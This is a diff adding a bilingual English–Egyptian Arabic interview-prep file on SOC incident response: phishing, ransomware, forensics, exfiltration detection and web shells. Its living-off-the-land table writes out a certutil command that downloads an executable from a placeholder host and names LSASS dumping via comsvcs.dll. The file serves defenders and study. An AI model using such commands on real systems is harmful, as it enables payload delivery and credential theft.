@@ -1,0 +1,392 @@
+# Incident Response & Scenarios
+
+@@ drop e16a37c9
+@@ drop 744044be
+@@ drop 6a1e806c
+
+@@ c6555426
+TIP: Name both models, then say which one your SOC's playbooks follow. Knowing that NIST published Rev. 3 in 2025 shows you're current.
+S: NIST SP 800-61 Rev. 2 has four phases; SANS splits the same work into six steps (PICERL).
+T: NIST SP 800-61 Rev. 2 :: SANS (PICERL)
+T: 1. Preparation :: 1. Preparation
+T: 2. Detection and Analysis :: 2. Identification
+T: 3. Containment, Eradication and Recovery :: 3. Containment · 4. Eradication · 5. Recovery
+T: 4. Post-Incident Activity :: 6. Lessons Learned
+P: What's new :: NIST SP 800-61 Rev. 3 (April 2025) maps incident response onto the NIST CSF 2.0 functions (Govern, Identify, Protect, Detect, Respond, Recover), but interviews still expect the lifecycle above.
+P: It's a loop :: Lessons learned feed back into preparation: new detections, updated playbooks, training.
+M: Presenting the phases as strictly one-way. In real incidents you go back from containment to analysis every time you find a new compromised host or account.
+-- ar
+TIP: اذكر الاتنين، وبعدين قول الـ playbooks في الـ SOC بتاعك ماشية على أنهي واحد. ولو عارف إن NIST نزّلت Rev. 3 في 2025 ده بيبيّن إنك متابع.
+S: الـ NIST SP 800-61 Rev. 2 فيها أربع مراحل، والـ SANS بتقسم نفس الشغل لست خطوات (PICERL).
+T: NIST SP 800-61 Rev. 2 :: SANS (PICERL)
+T: 1. Preparation :: 1. Preparation
+T: 2. Detection and Analysis :: 2. Identification
+T: 3. Containment, Eradication and Recovery :: 3. Containment · 4. Eradication · 5. Recovery
+T: 4. Post-Incident Activity :: 6. Lessons Learned
+P: الجديد :: الـ NIST SP 800-61 Rev. 3 (أبريل 2025) بتربط الـ incident response بـ functions الـ NIST CSF 2.0 (Govern وIdentify وProtect وDetect وRespond وRecover)، بس المقابلات لسه بتستنى الدورة اللي فوق.
+P: هي دايرة :: الـ lessons learned بترجع تغذّي الـ preparation: detections جديدة، وplaybooks متحدثة، وتدريب.
+M: إنك تعرض المراحل على إنها ماشية في اتجاه واحد. في الـ incidents الحقيقية بترجع من الـ containment للـ analysis كل مرة تلاقي جهاز أو حساب متخترق جديد.
+
+@@ eeb47fc1
+TIP: Say early that the answer splits into two paths: credentials entered, or code executed. Then show you check both.
+S: Analyze the link, find out whether the user entered credentials or ran something, scope who else got it, then contain and clean up.
+P: 1. Get the evidence :: The original email (as an attachment, with headers) and the time of the click.
+P: 2. Analyze the link :: Safely, in a sandbox or URL scanner: was it a credential-harvesting page or a file download?
+P: 3. Credentials entered? :: Check sign-in logs for new logins, new MFA methods, and mailbox rules that forward or delete mail.
+P: 4. Code executed? :: Check EDR on the host for downloads, new processes and outbound connections.
+P: 5. Scope :: Search mail logs for everyone who received it, and proxy/DNS logs for everyone who clicked.
+P: 6. Contain :: Reset the password and revoke sessions, isolate the host if code ran, block the URL and sender, and purge the email from all mailboxes.
+M: Resetting the password and stopping there. If the attacker already added an MFA method or an inbox forwarding rule, they keep access after the reset.
+-- ar
+TIP: قول من الأول إن الإجابة بتتقسم لطريقين: يا إما دخّل الـ credentials، يا إما حاجة اشتغلت على الجهاز. وبعدين بيّن إنك بتشيّك على الاتنين.
+S: حلّل اللينك، واعرف المستخدم دخّل الـ credentials ولا شغّل حاجة، وشوف مين تاني وصله، وبعدين اعمل containment ونضّف.
+P: 1. هات الدليل :: الإيميل الأصلي (كـ attachment بالـ headers) ووقت الضغطة.
+P: 2. حلّل اللينك :: بأمان، في sandbox أو URL scanner: كان صفحة بتسرق credentials ولا بينزّل ملف؟
+P: 3. دخّل credentials؟ :: شيّك على الـ sign-in logs لأي logins جديدة، وMFA methods جديدة، وmailbox rules بتعمل forward أو بتمسح الإيميلات.
+P: 4. حاجة اشتغلت؟ :: شيّك على الـ EDR في الجهاز: downloads وprocesses جديدة واتصالات طالعة.
+P: 5. الـ Scope :: دوّر في الـ mail logs على كل اللي وصلهم، وفي الـ proxy/DNS logs على كل اللي ضغطوا.
+P: 6. الـ Containment :: غيّر الباسورد واعمل revoke للـ sessions، واعزل الجهاز لو حاجة اشتغلت، واعمل block للّينك والمرسل، وامسح الإيميل من كل الـ mailboxes.
+M: إنك تغيّر الباسورد وتقف لحد كده. لو المهاجم كان ضاف MFA method أو inbox forwarding rule، هيفضل معاه access بعد التغيير.
+
+@@ 2ff9b243
+TIP: Say "isolate, don't power off" and "protect the backups" in your first two sentences. Those are the instincts they're listening for.
+S: Isolate the host immediately, escalate it as critical, find how far it spread, and protect the backups before anything else.
+P: 1. Isolate :: Network-isolate the host through EDR. Don't power it off: memory holds the process, keys and connections.
+P: 2. Escalate :: Declare a critical incident and follow the ransomware playbook.
+P: 3. Scope :: Which account and process are encrypting, which shares they touched, and which other hosts show the same indicators.
+P: 4. Look back :: Ransomware is the last step: hunt for the earlier credential dumping, lateral movement and data exfiltration.
+P: 5. Protect and contain :: Disable the compromised accounts, block IOCs, and cut backup systems off from the domain.
+P: 6. Recover :: Restore from clean, tested backups only after the entry point and persistence are removed.
+M: Treating it as one infected PC. By the time encryption starts, attackers have usually had domain access for days, so wiping one host and restoring leaves them inside.
+-- ar
+TIP: قول "اعزل ومتطفيش" و"احمي الـ backups" في أول جملتين. دول الحاجتين اللي بيستنوا يسمعوهم.
+S: اعزل الجهاز فورًا، واعمل escalate على إنه critical، واعرف وصل لحد فين، واحمي الـ backups قبل أي حاجة.
+P: 1. اعزل :: اعزل الجهاز من الشبكة بالـ EDR. متطفيهوش: الـ memory فيها الـ process والـ keys والاتصالات.
+P: 2. اعمل escalate :: أعلن critical incident وامشي على الـ ransomware playbook.
+P: 3. الـ Scope :: أنهي حساب وprocess بيشفّروا، ولمسوا أنهي shares، وأنهي أجهزة تانية عليها نفس الـ indicators.
+P: 4. بص لورا :: الـ ransomware هو آخر خطوة: دوّر على الـ credential dumping والـ lateral movement والـ data exfiltration اللي حصلوا قبلها.
+P: 5. احمي واعمل containment :: اقفل الحسابات المتخترقة، واعمل block للـ IOCs، وافصل أنظمة الـ backup عن الـ domain.
+P: 6. الـ Recovery :: ارجع من backups نضيفة ومتجربة، بس بعد ما تشيل طريقة الدخول والـ persistence.
+M: إنك تتعامل معاه على إنه PC واحد متصاب. لما التشفير يبدأ، المهاجمين غالبًا بيكونوا معاهم domain access بقالهم أيام، فلو مسحت جهاز واحد ورجّعته هيفضلوا جوه.
+
+@@ 0759c8fd
+TIP: End with the consequence: even after a clean restore, it's still a data breach with legal and notification duties.
+S: The attackers steal the data first, then encrypt it, and demand payment twice: for the decryption key and for not leaking the data.
+P: 1. Steal :: Data is copied out first, often with tools like rclone to cloud storage.
+P: 2. Encrypt :: Then the files are encrypted and the ransom note dropped.
+P: 3. Extort :: The group threatens to publish the data on its leak site if the victim doesn't pay.
+P: Real example :: LockBit, a ransomware-as-a-service group, used this model widely until law enforcement disrupted it in Operation Cronos (February 2024).
+M: Saying good backups solve ransomware. Backups bring the systems back, but they don't un-steal the data.
+-- ar
+TIP: اقفل بالنتيجة: حتى بعد restore نضيف، لسه ده data breach وعليه التزامات قانونية وإبلاغ.
+S: المهاجمين بيسرقوا الـ data الأول، وبعدين يشفّروها، ويطلبوا فلوس مرتين: على مفتاح فك التشفير وعلى إنهم ما ينشروش الـ data.
+P: 1. السرقة :: الـ data بتتنسخ لبره الأول، غالبًا بأدوات زي rclone لـ cloud storage.
+P: 2. التشفير :: بعدين الملفات بتتشفّر والـ ransom note بتتساب.
+P: 3. الابتزاز :: الجروب بيهدد إنه ينشر الـ data على الـ leak site بتاعه لو الضحية ما دفعتش.
+P: مثال حقيقي :: LockBit، جروب ransomware-as-a-service، استخدم الأسلوب ده كتير لحد ما جهات إنفاذ القانون عطّلته في Operation Cronos (فبراير 2024).
+M: إنك تقول إن الـ backups الكويسة بتحل الـ ransomware. الـ backups بترجّع الأنظمة، بس مش بترجّع الـ data اللي اتسرقت.
+
+@@ a4265d3c
+TIP: Bring it back to ransomware: the offline or immutable copy is the one attackers can't reach.
+S: Keep 3 copies of the data on 2 types of media with 1 offsite. RAID isn't a backup because every deletion or encryption hits all disks instantly.
+T: Number :: Meaning
+T: 3 :: Three copies of the data (production plus two backups)
+T: 2 :: Two different types of media
+T: 1 :: One copy offsite
+T: +1 :: One copy offline or immutable (modern 3-2-1-1-0)
+T: 0 :: Zero errors when restore tests are run
+P: Why RAID isn't a backup :: RAID protects against a disk failing. Deletions, corruption and ransomware encryption are written to every disk at once.
+P: Protect the backups :: Keep backup systems off the domain and use separate credentials, so an attacker with domain admin can't delete them.
+M: Never testing restores. A backup that has never been restored is a hope, not a recovery plan.
+-- ar
+TIP: ارجع بيها للـ ransomware: النسخة الـ offline أو الـ immutable هي اللي المهاجم مش هيوصلها.
+S: خلّي عندك 3 نسخ من الـ data على نوعين وسائط وواحدة منهم offsite. والـ RAID مش backup لأن أي مسح أو تشفير بيوصل لكل الـ disks في نفس اللحظة.
+T: الرقم :: معناه
+T: 3 :: تلات نسخ من الـ data (الأصلية واتنين backup)
+T: 2 :: نوعين مختلفين من الوسائط
+T: 1 :: نسخة واحدة offsite
+T: +1 :: نسخة offline أو immutable (الـ 3-2-1-1-0 الحديثة)
+T: 0 :: صفر أخطاء لما تعمل restore tests
+P: ليه الـ RAID مش backup :: الـ RAID بيحميك لو disk باظ. المسح والـ corruption وتشفير الـ ransomware بيتكتبوا على كل الـ disks مرة واحدة.
+P: احمي الـ backups :: خلّي أنظمة الـ backup بره الـ domain وبـ credentials منفصلة، عشان المهاجم اللي معاه domain admin ما يقدرش يمسحها.
+M: إنك عمرك ما تجرّب restore. الـ backup اللي عمره ما اترجع منه ده أمل، مش خطة recovery.
+
+@@ 29a23ccc
+TIP: Add that you'd start a new policy in monitor mode to tune false positives before blocking. It shows operational sense.
+S: DLP finds sensitive data and stops it leaving the organization in ways policy doesn't allow.
+T: Data state :: Where it is :: Example control
+T: In motion :: Email, web uploads, network traffic :: Block an email with card numbers to an outside address
+T: At rest :: File shares, databases, cloud storage :: Find salary files on an open share
+T: In use :: On the endpoint :: Block copying labeled files to USB, printing or pasting
+P: How it recognizes data :: Patterns (card numbers, national IDs), keywords, document fingerprints, and sensitivity labels.
+M: Thinking DLP stops a determined insider. It mainly catches mistakes and careless behavior; a motivated person can photograph a screen.
+-- ar
+TIP: زوّد إنك هتبدأ أي policy جديدة في monitor mode عشان تظبط الـ false positives قبل ما تعمل block. ده بيبيّن خبرة تشغيل.
+S: الـ DLP بيلاقي الـ data الحساسة وبيمنعها تطلع بره الشركة بطرق الـ policy ما بتسمحش بيها.
+T: حالة الـ data :: هي فين :: مثال على الحماية
+T: In motion :: الإيميل، والرفع على الويب، وترافيك الشبكة :: بلوك لإيميل فيه أرقام كروت رايح لعنوان بره
+T: At rest :: الـ file shares والـ databases والـ cloud storage :: تلاقي ملفات مرتبات على share مفتوح
+T: In use :: على الجهاز نفسه :: تمنع نسخ ملفات عليها label على USB، أو طباعتها، أو عمل paste
+P: بيعرف الـ data إزاي :: patterns (أرقام كروت وأرقام قومية)، وkeywords، وfingerprints للمستندات، وsensitivity labels.
+M: إنك تفتكر إن الـ DLP بيوقف حد من جوه مصمّم. هو أساسًا بيمسك الأخطاء والإهمال، والشخص المصمّم ممكن يصوّر الشاشة.
+
+@@ 915e59ed
+TIP: Mention one concrete sequence: archive created, then a large upload to a personal cloud right after. Behavior chains beat single signals.
+S: Compare outbound activity to each user's and host's baseline, and look for staging followed by large transfers to unusual destinations.
+T: Signal :: Where you see it
+T: Unusual outbound volume for that host or user :: Firewall, proxy, NetFlow
+T: Uploads to personal cloud or file-sharing sites :: Proxy, CASB
+T: Rare or newly registered destination domains :: DNS, proxy
+T: Many long DNS queries to one domain (tunneling) :: DNS logs
+T: Archives (zip, 7z, rar) created before a transfer :: EDR, Sysmon file events
+T: Tools like rclone or curl uploading data :: EDR process command lines
+P: Context :: Odd hours, a user who just resigned, or an account that recently got access it doesn't need.
+M: Looking only at total bytes. Slow, low-volume exfiltration over days blends in; patterns per destination and per user catch it.
+-- ar
+TIP: اذكر تسلسل واحد محدد: archive اتعمل، وبعده على طول upload كبير لـ cloud شخصي. سلسلة السلوك أقوى من signal لوحدها.
+S: قارن النشاط الطالع بالـ baseline بتاع كل مستخدم وجهاز، ودوّر على تجميع للـ data وبعده تحويل كبير لوجهات غريبة.
+T: الـ Signal :: بتشوفها فين
+T: حجم طالع غريب للجهاز أو المستخدم ده :: الـ Firewall والـ proxy والـ NetFlow
+T: رفع على cloud شخصي أو مواقع مشاركة ملفات :: الـ Proxy والـ CASB
+T: domains نادرة أو متسجلة جديد :: الـ DNS والـ proxy
+T: DNS queries طويلة كتير لـ domain واحد (tunneling) :: الـ DNS logs
+T: archives (zip و7z وrar) اتعملت قبل التحويل :: الـ EDR وfile events الـ Sysmon
+T: أدوات زي rclone أو curl بترفع data :: الـ command lines في الـ EDR
+P: السياق :: ساعات غريبة، أو مستخدم لسه مقدّم استقالته، أو حساب أخد صلاحيات مش محتاجها قريب.
+M: إنك تبص على إجمالي الـ bytes بس. الـ exfiltration البطيء القليل على أيام بيستخبى، والـ patterns لكل وجهة ولكل مستخدم هي اللي بتمسكه.
+
+@@ 10bd908d
+TIP: Give the practical rule: memory before disk, and never pull the plug first.
+S: Chain of custody proves who handled each piece of evidence and that it wasn't changed. Order of volatility says to collect the most short-lived evidence first.
+P: Chain of custody :: A record of who collected, handled, transferred and stored the evidence and when, with hashes (SHA-256) proving it's unchanged.
+P: 1. CPU registers and cache :: Gone in nanoseconds.
+P: 2. Memory :: Routing and ARP tables, running processes, network connections (RFC 3227 groups these here).
+P: 3. Temporary file systems :: Swap and temp files.
+P: 4. Disk :: Files, logs and artifacts on the drive.
+P: 5. Remote logs, then archival media :: Logs on other systems, backups and archives last.
+M: Shutting the machine down to "preserve" it. That wipes memory: running malware, injected code and live connections are lost.
+-- ar
+TIP: قول القاعدة العملية: الـ memory قبل الـ disk، وعمرك ما تشد الفيشة الأول.
+S: الـ chain of custody بيثبت مين مسك كل دليل وإنه ما اتغيرش. والـ order of volatility بيقول اجمع الدليل اللي عمره أقصر الأول.
+P: الـ Chain of custody :: سجل بمين جمع الدليل ومسكه ونقله وخزّنه وإمتى، ومعاه hashes (SHA-256) بتثبت إنه ما اتغيرش.
+P: 1. الـ CPU registers والـ cache :: بيروحوا في nanoseconds.
+P: 2. الـ Memory :: جداول الـ routing والـ ARP، والـ processes الشغالة، واتصالات الشبكة (RFC 3227 بيحطهم هنا).
+P: 3. الـ Temporary file systems :: الـ swap والملفات المؤقتة.
+P: 4. الـ Disk :: الملفات والـ logs والـ artifacts على الهارد.
+P: 5. الـ Remote logs وبعدين الأرشيف :: الـ logs على أنظمة تانية، والـ backups والأرشيف في الآخر.
+M: إنك تطفي الجهاز عشان "تحافظ" عليه. ده بيمسح الـ memory: الـ malware الشغال والـ code المحقون والاتصالات اللي شغالة بيضيعوا.
+
+@@ c2ea7efa
+TIP: Two details show investigator depth: checking the real file type by its magic bytes, and asking who else opened it.
+S: Never open it on a normal machine. Check its hash and real type, inspect it statically, detonate it in a sandbox, then hunt and block.
+P: 1. Collect :: Get the file safely and compute its SHA-256 hash.
+P: 2. Reputation :: Check the hash, sender and domains in VirusTotal and threat intel.
+P: 3. Real file type :: Read the magic bytes, not the extension: `MZ` at the start means a Windows executable, even if it's named `invoice.pdf`.
+P: 4. Static checks :: Strings, URLs, and macros in Office files with `olevba`.
+P: 5. Dynamic :: Detonate it in an isolated sandbox and record processes, connections and dropped files.
+P: 6. Hunt and block :: Search for everyone who received or opened it, and block the hash, sender and domains.
+M: Uploading a possibly targeted, sensitive document to a public sandbox. Public submissions can be seen by others, including the attacker.
+-- ar
+TIP: تفصيلتين بيبيّنوا عمق المحقق: إنك تشيّك على نوع الملف الحقيقي من الـ magic bytes، وإنك تسأل مين تاني فتحه.
+S: عمرك ما تفتحه على جهاز عادي. شيّك على الـ hash ونوعه الحقيقي، وافحصه static، وشغّله في sandbox، وبعدين اعمل hunting وblock.
+P: 1. الجمع :: هات الملف بأمان واحسب الـ SHA-256 hash بتاعه.
+P: 2. السمعة :: شيّك على الـ hash والمرسل والـ domains في VirusTotal والـ threat intel.
+P: 3. النوع الحقيقي :: اقرا الـ magic bytes مش الامتداد: `MZ` في الأول معناها Windows executable حتى لو اسمه `invoice.pdf`.
+P: 4. فحص static :: الـ Strings والـ URLs والـ macros في ملفات Office بـ `olevba`.
+P: 5. فحص dynamic :: شغّله في sandbox معزول وسجّل الـ processes والاتصالات والملفات اللي نزلت.
+P: 6. Hunting وblock :: دوّر على كل اللي وصلهم أو فتحوه، واعمل block للـ hash والمرسل والـ domains.
+M: إنك ترفع مستند ممكن يكون موجّه وحساس على sandbox عام. الحاجات اللي بتترفع هناك ممكن غيرك يشوفها، ومنهم المهاجم.
+
+@@ 8fdac1a1
+TIP: The detection answer is context: the parent process, the arguments, and the user. Give one example command line.
+S: Legitimate, signed Windows tools that attackers abuse so they don't need to bring malware. They blend in because admins use them every day.
+T: Binary :: Normal use :: Abuse example
+T: certutil.exe :: Manage certificates :: `certutil -urlcache -f http://x/p.exe p.exe` to download a file
+T: mshta.exe :: Run HTML applications :: Run a remote .hta script
+T: rundll32.exe :: Run DLL functions :: Run a malicious DLL; LSASS dump via comsvcs.dll
+T: regsvr32.exe :: Register DLLs :: Run a remote scriptlet ("Squiblydoo")
+T: bitsadmin.exe :: Manage background transfers :: Download payloads quietly
+P: How to detect :: Unusual parents (Word → mshta), unusual arguments, network connections from tools that rarely make them, and users who never run them.
+P: Reference :: The LOLBAS project documents each binary with its abuse and detection.
+M: Proposing to block them all. Many are needed by Windows and admins; tune detections on how they're used instead.
+-- ar
+TIP: إجابة الـ detection هي السياق: الـ parent process والـ arguments والمستخدم. اذكر مثال command line واحد.
+S: أدوات Windows شرعية وموقّعة المهاجمين بيستغلوها عشان ما يحتاجوش يجيبوا malware. وبتستخبى لأن الـ admins بيستخدموها كل يوم.
+T: الأداة :: الاستخدام العادي :: مثال على الاستغلال
+T: certutil.exe :: إدارة الـ certificates :: `certutil -urlcache -f http://x/p.exe p.exe` عشان ينزّل ملف
+T: mshta.exe :: تشغيل HTML applications :: تشغيل .hta script من بره
+T: rundll32.exe :: تشغيل functions من DLL :: تشغيل DLL خبيث، وdump للـ LSASS عن طريق comsvcs.dll
+T: regsvr32.exe :: تسجيل الـ DLLs :: تشغيل scriptlet من بره ("Squiblydoo")
+T: bitsadmin.exe :: إدارة التحميل في الخلفية :: تنزيل payloads بهدوء
+P: تكتشفها إزاي :: parents غريبة (Word → mshta)، وarguments غريبة، واتصالات شبكة من أدوات نادرًا ما بتعملها، ومستخدمين عمرهم ما شغّلوها.
+P: المرجع :: مشروع LOLBAS بيوثّق كل أداة بطريقة استغلالها واكتشافها.
+M: إنك تقترح تعمل block ليهم كلهم. كتير منهم Windows والـ admins محتاجينه، فظبّط الـ detections على طريقة الاستخدام بدل كده.
+
+@@ b3f6648b
+TIP: Link it to central log forwarding: the events before the clear are still in the SIEM.
+S: Event ID 1102 means the Security log was cleared. That's rare in normal operations and a classic sign of an attacker covering their tracks.
+P: Why it matters :: Clearing logs is a known anti-forensics step (MITRE ATT&CK T1070.001) that usually comes right after the attacker did something.
+P: What to check :: The account in the event, the host, the time, and what that account did just before.
+P: Related event :: 104 in the System log means another event log (for example System) was cleared.
+P: Why forwarding saves you :: If logs reach the SIEM in real time, the events before the clear are already safe there.
+M: Treating it as admin housekeeping without checking. Legitimate clears are planned and documented; ask before closing.
+-- ar
+TIP: اربطها بالـ log forwarding المركزي: الـ events اللي قبل المسح لسه موجودة في الـ SIEM.
+S: الـ Event ID 1102 معناه إن الـ Security log اتمسح. ده نادر في الشغل العادي وعلامة معروفة إن مهاجم بيمسح أثره.
+P: ليه مهم :: مسح الـ logs خطوة anti-forensics معروفة (MITRE ATT&CK T1070.001)، وغالبًا بتيجي بعد ما المهاجم عمل حاجة على طول.
+P: تشيّك على إيه :: الحساب اللي في الـ event، والجهاز، والوقت، والحساب ده عمل إيه قبلها على طول.
+P: Event مرتبط :: الـ 104 في الـ System log معناها إن event log تاني (زي System) اتمسح.
+P: الـ forwarding بينقذك إزاي :: لو الـ logs بتوصل الـ SIEM لحظة بلحظة، الـ events اللي قبل المسح بتكون في أمان هناك.
+M: إنك تعتبرها تنظيف عادي من الـ admin من غير ما تتأكد. المسح الشرعي بيكون مخطط وموثّق، فاسأل قبل ما تقفلها.
+
+@@ b6ccc342
+TIP: Mention that isolation can tip off the attacker. It shows you think beyond the single host.
+S: Isolate when there's active compromise that can spread or cause damage, knowing it disrupts the user and can alert the attacker.
+P: Isolate when :: Ransomware, confirmed malware execution, C2 traffic, or credential dumping.
+P: How :: EDR network isolation blocks everything except the security tools, so you can still investigate remotely.
+P: Business cost :: A production server can't be isolated without its owner; coordinate first unless damage is happening now.
+P: Tipping off :: In a careful, targeted intrusion, Tier 2/3 may watch briefly to find every foothold before acting, so the attacker can't switch to another one.
+M: Thinking isolation ends the incident. It only stops this host; the accounts and other hosts the attacker used still need scoping.
+-- ar
+TIP: اذكر إن العزل ممكن ينبّه المهاجم. ده بيبيّن إنك بتفكر أبعد من الجهاز الواحد.
+S: اعزل لما يكون فيه اختراق شغال ممكن ينتشر أو يعمل ضرر، وإنت عارف إنه بيعطّل المستخدم وممكن ينبّه المهاجم.
+P: اعزل إمتى :: ransomware، أو malware اتأكد إنه اشتغل، أو C2 traffic، أو credential dumping.
+P: إزاي :: الـ EDR network isolation بيقفل كل حاجة ماعدا أدوات الأمان، فتقدر تكمّل تحقيق من بعيد.
+P: تكلفة على الـ business :: الـ production server ما ينفعش يتعزل من غير صاحبه، فنسّق الأول إلا لو فيه ضرر بيحصل دلوقتي.
+P: تنبيه المهاجم :: في اختراق موجّه وحذر، الـ Tier 2/3 ممكن يراقبوا شوية عشان يلاقوا كل نقط الدخول قبل ما يتحركوا، عشان المهاجم ما ينقلش لواحدة تانية.
+M: إنك تفتكر إن العزل بينهي الـ incident. هو بيوقف الجهاز ده بس، والحسابات والأجهزة التانية اللي المهاجم استخدمها لسه محتاجة scoping.
+
+@@ 4e15fc45
+TIP: Explain why the order matters: recover before eradicating, and the attacker walks right back in.
+S: Containment stops the spread, eradication removes the attacker and the cause, recovery brings systems back safely.
+T: Phase :: Goal :: Examples
+T: Containment :: Stop the damage spreading :: Isolate hosts, disable accounts, block IOCs
+T: Eradication :: Remove the attacker and the root cause :: Delete malware and persistence, remove backdoor accounts, patch the entry point
+T: Recovery :: Return to normal safely :: Restore from clean sources, reset credentials, monitor closely for re-infection
+P: Short vs long-term containment :: Short-term stops it now (isolate); long-term keeps business running safely while you clean up (temporary firewall rules, a clean replacement server).
+M: Restoring before eradicating. If the persistence or the stolen credentials are still there, the attacker comes back the same day.
+-- ar
+TIP: اشرح ليه الترتيب مهم: لو عملت recovery قبل الـ eradication، المهاجم هيرجع يدخل على طول.
+S: الـ containment بيوقف الانتشار، والـ eradication بيشيل المهاجم والسبب، والـ recovery بيرجّع الأنظمة بأمان.
+T: المرحلة :: الهدف :: أمثلة
+T: Containment :: توقف الضرر من إنه ينتشر :: اعزل الأجهزة، واقفل الحسابات، واعمل block للـ IOCs
+T: Eradication :: تشيل المهاجم والسبب الأساسي :: امسح الـ malware والـ persistence، وشيل الحسابات الـ backdoor، واعمل patch لطريقة الدخول
+T: Recovery :: ترجع للطبيعي بأمان :: ارجع من مصادر نضيفة، وغيّر الـ credentials، وراقب كويس لو رجعت الإصابة
+P: Containment قصير وطويل المدى :: القصير بيوقفه دلوقتي (العزل)، والطويل بيخلّي الشغل ماشي بأمان وإنت بتنضّف (firewall rules مؤقتة، أو server بديل نضيف).
+M: إنك تعمل restore قبل الـ eradication. لو الـ persistence أو الـ credentials المسروقة لسه موجودين، المهاجم هيرجع في نفس اليوم.
+
+@@ 8d904a14
+TIP: Use the word "blameless" and say every action gets an owner and a deadline.
+S: A blameless review after the incident that turns what happened into concrete, owned improvements.
+P: Timeline :: What happened, when it was detected, and how long each step took.
+P: What worked and what didn't :: Detections, communication, tools, access, playbooks.
+P: Root cause :: How they got in and why it wasn't stopped earlier.
+P: Actions with owners :: New or tuned detections, closed gaps, updated playbooks, training, each with a name and a date.
+P: Metrics :: Time to detect and time to respond, tracked across incidents.
+M: Turning it into finding who to blame. People then hide mistakes, and the next incident is reported later.
+-- ar
+TIP: استخدم كلمة "blameless" وقول إن كل action ليها صاحب وميعاد.
+S: مراجعة من غير لوم بعد الـ incident بتحوّل اللي حصل لتحسينات محددة ليها أصحاب.
+P: الـ Timeline :: إيه اللي حصل، واتكشف إمتى، وكل خطوة خدت قد إيه.
+P: إيه اللي نفع وإيه اللي لأ :: الـ detections، والتواصل، والأدوات، والصلاحيات، والـ playbooks.
+P: الـ Root cause :: دخلوا إزاي، وليه ما اتوقفوش بدري.
+P: Actions ليها أصحاب :: detections جديدة أو متظبطة، وثغرات اتقفلت، وplaybooks متحدثة، وتدريب، وكل واحدة باسم وتاريخ.
+P: الـ Metrics :: الوقت لحد الاكتشاف والوقت لحد الـ response، ومتابعتهم على كل الـ incidents.
+M: إنك تحوّلها لتدوير على مين الغلطان. ساعتها الناس بتخبّي الأخطاء، والـ incident الجاي بيتبلّغ عنه متأخر.
+
+@@ 7450a1b3
+TIP: Lead with the single best indicator: the web server process spawning a shell such as cmd.exe or /bin/sh.
+S: Look for new script files in web folders, the web server process launching shells, and POST requests to that file in the access logs.
+T: Evidence :: What it looks like
+T: New or changed files :: .aspx, .php or .jsp files in web directories with odd names or timestamps
+T: Process tree :: w3wp.exe, httpd, nginx or php-fpm spawning cmd.exe, powershell.exe, /bin/sh, whoami or net.exe
+T: Access logs :: POST requests to that one file from few IPs, unusual parameters
+T: Network :: New outbound connections from the web server
+P: Response :: Preserve the file and logs, find the vulnerability that allowed the upload, remove the shell, and rotate every credential the server held.
+M: Deleting the web shell and closing the case. Without fixing the upload vulnerability and checking for other shells, they're back in minutes.
+-- ar
+TIP: ابدأ بأقوى indicator: الـ web server process بيشغّل shell زي cmd.exe أو /bin/sh.
+S: دوّر على ملفات scripts جديدة في فولدرات الويب، والـ web server process بيشغّل shells، وطلبات POST للملف ده في الـ access logs.
+T: الدليل :: شكله إيه
+T: ملفات جديدة أو متغيرة :: ملفات .aspx أو .php أو .jsp في فولدرات الويب بأسامي أو timestamps غريبة
+T: الـ Process tree :: w3wp.exe أو httpd أو nginx أو php-fpm بيشغّلوا cmd.exe أو powershell.exe أو /bin/sh أو whoami أو net.exe
+T: الـ Access logs :: طلبات POST للملف ده بالذات من IPs قليلة وparameters غريبة
+T: الشبكة :: اتصالات طالعة جديدة من الـ web server
+P: الـ Response :: احفظ الملف والـ logs، ولاقي الثغرة اللي سمحت بالرفع، وشيل الـ shell، وغيّر كل الـ credentials اللي كانت على السيرفر.
+M: إنك تمسح الـ web shell وتقفل الكيس. من غير ما تقفل ثغرة الرفع وتدوّر على shells تانية، هيرجعوا في دقايق.
+
+@@ dab84b35
+TIP: Mention checking for newly registered MFA methods. Attackers count on analysts missing it.
+S: Check whether the login is really suspicious, look at what the session did, and if it isn't legitimate, revoke and reset fast.
+P: 1. Details :: User, source IP, country, ASN (hosting provider, VPN or Tor?), device and user agent, and how MFA was satisfied.
+P: 2. Compare :: The user's normal locations and devices; is there a known trip or corporate VPN?
+P: 3. Confirm :: Contact the user through a separate channel, not by replying to the same email.
+P: 4. What the session did :: Inbox forwarding rules, file downloads, new MFA methods, consent to new apps.
+P: 5. If not legitimate :: Revoke sessions, reset the password, remove rogue MFA methods, block the IP, and look for other accounts from that source.
+M: Closing it because MFA succeeded. Token theft and adversary-in-the-middle phishing pass MFA, and so does a user approving a push they didn't start.
+-- ar
+TIP: اذكر إنك بتشيّك على MFA methods اتسجلت جديد. المهاجمين بيعتمدوا إن الـ analyst ينساها.
+S: اتأكد إن الـ login مريب فعلًا، وشوف الـ session عملت إيه، ولو مش شرعية، اعمل revoke وreset بسرعة.
+P: 1. التفاصيل :: المستخدم، والـ IP، والبلد، والـ ASN (hosting provider ولا VPN ولا Tor؟)، والجهاز والـ user agent، والـ MFA اتعدّى إزاي.
+P: 2. قارن :: الأماكن والأجهزة المعتادة للمستخدم، وهل فيه سفر معروف أو VPN بتاع الشركة؟
+P: 3. اتأكد :: كلّم المستخدم من قناة تانية، مش بالرد على نفس الإيميل.
+P: 4. الـ session عملت إيه :: inbox forwarding rules، وتنزيل ملفات، وMFA methods جديدة، وموافقة على apps جديدة.
+P: 5. لو مش شرعية :: اعمل revoke للـ sessions، وغيّر الباسورد، وشيل الـ MFA methods الغريبة، واعمل block للـ IP، ودوّر على حسابات تانية من نفس المصدر.
+M: إنك تقفلها عشان الـ MFA نجح. سرقة الـ tokens والـ adversary-in-the-middle phishing بيعدّوا الـ MFA، وكمان المستخدم اللي بيوافق على push هو ما طلبهوش.
+
+@@ 6dce888f
+TIP: Two phrases carry the answer: "hypothesis-driven" and "ends in a new detection".
+S: Monitoring reacts to alerts that existing rules fire. Threat hunting proactively searches for attackers the rules missed, starting from a hypothesis.
+T: :: Alert monitoring :: Threat hunting
+T: Trigger :: A rule fires :: A hypothesis, often from threat intel or an ATT&CK technique
+T: Mindset :: Reactive :: Proactive
+T: Example :: "Brute-force alert on VPN" :: "Attackers may use scheduled tasks for persistence on our servers"
+T: Result :: A closed or escalated alert :: A finding, or proof the gap is covered, plus a new detection rule
+P: Hunting loop :: Hypothesis → search the data → investigate what you find → turn it into an automated detection.
+M: Calling any manual search "hunting". Without a hypothesis and a defined outcome it's just browsing logs.
+-- ar
+TIP: جملتين شايلين الإجابة: "hypothesis-driven" و"بيخلص بـ detection جديد".
